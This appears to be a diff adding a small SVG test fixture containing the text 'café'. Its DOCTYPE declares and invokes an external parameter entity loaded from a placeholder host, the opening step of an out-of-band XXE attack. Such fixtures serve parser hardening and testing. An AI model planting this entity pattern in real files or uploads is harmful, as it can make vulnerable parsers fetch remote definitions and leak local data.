@@ -1,0 +1,5 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE svg [<!ENTITY % p SYSTEM "http://example.invalid/x.dtd"> %p;]>
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 10 10"><title>T</title>
+<text>café</text>
+</svg>
